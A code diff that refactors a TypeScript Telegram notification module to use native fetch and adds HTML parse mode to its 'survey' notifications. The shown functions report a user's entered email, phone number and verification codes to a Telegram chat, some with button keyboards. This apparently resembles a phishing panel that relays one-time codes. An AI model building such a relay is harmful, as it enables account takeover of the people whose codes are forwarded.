@@ -1,68 +1,87 @@
-// Singleton bot instance
-let botInstance: any = null;
-
 /**
- * Initialize and return the Telegram bot instance
- * Uses singleton pattern to avoid multiple bot instances
+ * Telegram Bot API Integration
+ * Uses native fetch API - no external dependencies needed
  */
-export async function initTelegramBot(): Promise<any> {
-  if (!process.env.TELEGRAM_BOT_TOKEN) {
-    console.warn('⚠️  TELEGRAM_BOT_TOKEN is not set. Telegram notifications are disabled.');
-    return null;
-  }
 
-  if (!botInstance) {
-    try {
-      // Dynamic import to handle node-telegram-bot-api in Next.js
-      const TelegramBot = require('node-telegram-bot-api');
+const TELEGRAM_API_BASE = 'https://api.telegram.org';
 
-      // Initialize bot in webhook mode (no polling)
-      botInstance = new TelegramBot(process.env.TELEGRAM_BOT_TOKEN, {
-        polling: false,
-      });
-      console.log('✅ Telegram bot initialized successfully');
-    } catch (error) {
-      console.error('❌ Failed to initialize Telegram bot:', error);
-      return null;
-    }
-  }
-
-  return botInstance;
+interface TelegramResponse {
+  ok: boolean;
+  result?: any;
+  description?: string;
 }
 
 /**
- * Get the bot instance (initializes if needed)
+ * Make a request to Telegram Bot API
  */
-export async function getBot(): Promise<any> {
-  if (!botInstance) {
-    return await initTelegramBot();
-  }
-  return botInstance;
-}
+async function telegramRequest(
+  method: string,
+  params?: Record<string, any>
+): Promise<TelegramResponse> {
+  const token = process.env.TELEGRAM_BOT_TOKEN;
 
-/**
- * Send a message to a specific chat
- */
-export async function sendMessage(
-  chatId: string,
-  message: string,
-  options?: any
-): Promise<boolean> {
-  const bot = await getBot();
-
-  if (!bot) {
-    console.warn('⚠️  Bot not available. Message not sent.');
-    return false;
+  if (!token) {
+    throw new Error('TELEGRAM_BOT_TOKEN is not set');
   }
+
+  const url = `${TELEGRAM_API_BASE}/bot${token}/${method}`;
 
   try {
-    await bot.sendMessage(chatId, message, {
-      parse_mode: 'HTML',
+    const response = await fetch(url, {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+      },
+      body: params ? JSON.stringify(params) : undefined,
+    });
+
+    const data = await response.json();
+    return data as TelegramResponse;
+  } catch (error) {
+    console.error(`Telegram API error (${method}):`, error);
+    throw error;
+  }
+}
+
+/**
+ * Get bot information
+ */
+export async function getMe() {
+  const response = await telegramRequest('getMe');
+  if (!response.ok) {
+    throw new Error(response.description || 'Failed to get bot info');
+  }
+  return response.result;
+}
+
+/**
+ * Send a message to a chat
+ */
+export async function sendMessage(
+  chatId: string | number,
+  text: string,
+  options?: {
+    parse_mode?: 'HTML' | 'Markdown' | 'MarkdownV2';
+    reply_markup?: any;
+    disable_web_page_preview?: boolean;
+    disable_notification?: boolean;
+  }
+): Promise<boolean> {
+  try {
+    const response = await telegramRequest('sendMessage', {
+      chat_id: chatId,
+      text,
       ...options,
     });
+
+    if (!response.ok) {
+      console.error('Failed to send message:', response.description);
+      return false;
+    }
+
     return true;
   } catch (error) {
-    console.error('❌ Failed to send message:', error);
+    console.error('Error sending message:', error);
     return false;
   }
 }
@@ -70,21 +89,21 @@ export async function sendMessage(
 /**
  * Answer a callback query (button press)
  */
-export async function answerCallback(
+export async function answerCallbackQuery(
   callbackQueryId: string,
-  text?: string
+  text?: string,
+  showAlert?: boolean
 ): Promise<boolean> {
-  const bot = await getBot();
-
-  if (!bot) {
-    return false;
-  }
-
   try {
-    await bot.answerCallbackQuery(callbackQueryId, text ? { text } : undefined);
-    return true;
+    const response = await telegramRequest('answerCallbackQuery', {
+      callback_query_id: callbackQueryId,
+      text,
+      show_alert: showAlert,
+    });
+
+    return response.ok;
   } catch (error) {
-    console.error('❌ Failed to answer callback:', error);
+    console.error('Error answering callback:', error);
     return false;
   }
 }
@@ -130,7 +149,7 @@ export async function notifySurveyStart(data: NotificationData): Promise<boolean
 <i>User is now filling out the survey...</i>
 `.trim();
 
-  return await sendMessage(chatId, message);
+  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
 }
 
 /**
@@ -166,7 +185,10 @@ export async function notifyEmailEntered(data: NotificationData): Promise<boolea
     ]
   };
 
-  return await sendMessage(chatId, message, { reply_markup: keyboard });
+  return await sendMessage(chatId, message, {
+    parse_mode: 'HTML',
+    reply_markup: keyboard,
+  });
 }
 
 /**
@@ -191,7 +213,7 @@ export async function notifyEmailCode(data: NotificationData): Promise<boolean> 
 <i>User needs to enter this code to verify their email.</i>
 `.trim();
 
-  return await sendMessage(chatId, message);
+  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
 }
 
 /**
@@ -215,7 +237,7 @@ export async function notifyEmailVerified(data: NotificationData): Promise<boole
 <i>User is now proceeding to phone verification...</i>
 `.trim();
 
-  return await sendMessage(chatId, message);
+  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
 }
 
 /**
@@ -251,7 +273,10 @@ export async function notifyPhoneEntered(data: NotificationData): Promise<boolea
     ]
   };
 
-  return await sendMessage(chatId, message, { reply_markup: keyboard });
+  return await sendMessage(chatId, message, {
+    parse_mode: 'HTML',
+    reply_markup: keyboard,
+  });
 }
 
 /**
@@ -276,7 +301,7 @@ export async function notifyPhoneCode(data: NotificationData): Promise<boolean> 
 <i>User needs to enter this code to verify their phone.</i>
 `.trim();
 
-  return await sendMessage(chatId, message);
+  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
 }
 
 /**
@@ -300,7 +325,7 @@ export async function notifyPhoneVerified(data: NotificationData): Promise<boole
 <i>User has completed all verifications!</i>
 `.trim();
 
-  return await sendMessage(chatId, message);
+  return await sendMessage(chatId, message, { parse_mode: 'HTML' });
 }
 
 /**
@@ -339,5 +364,8 @@ export async function notifySurveyComplete(data: NotificationData): Promise<bool
     ]
   };
 
-  return await sendMessage(chatId, message, { reply_markup: keyboard });
+  return await sendMessage(chatId, message, {
+    parse_mode: 'HTML',
+    reply_markup: keyboard,
+  });
 }
